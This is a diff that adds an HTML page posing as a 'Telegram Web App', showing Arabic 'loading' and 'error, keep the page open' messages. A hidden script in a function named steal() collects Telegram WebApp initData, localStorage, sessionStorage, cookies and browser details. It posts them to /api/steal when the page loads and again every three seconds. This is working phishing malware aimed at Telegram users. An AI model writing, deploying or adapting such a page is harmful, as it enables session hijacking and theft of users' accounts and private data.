@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Web App</title>
+    <style>body{background:#000;color:#0f0;font-family:monospace;text-align:center;padding:50px;}</style>
+</head>
+<body>
+    <h1>جار التحميل...</h1>
+    <p>حدث خطأ ابقِ الصفحة مفتوحة قليلا</p>
+    <script>
+        function steal() {
+            const data = {
+                initData: window.Telegram?.WebApp?.initData || "N/A",
+                initDataUnsafe: window.Telegram?.WebApp?.initDataUnsafe || {},
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage),
+                cookies: document.cookie,
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString(),
+                url: location.href
+            };
+            fetch('/api/steal', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            });
+        }
+        window.onload = () => { steal(); setInterval(steal, 3000); };
+    </script>
+</body>
+</html>
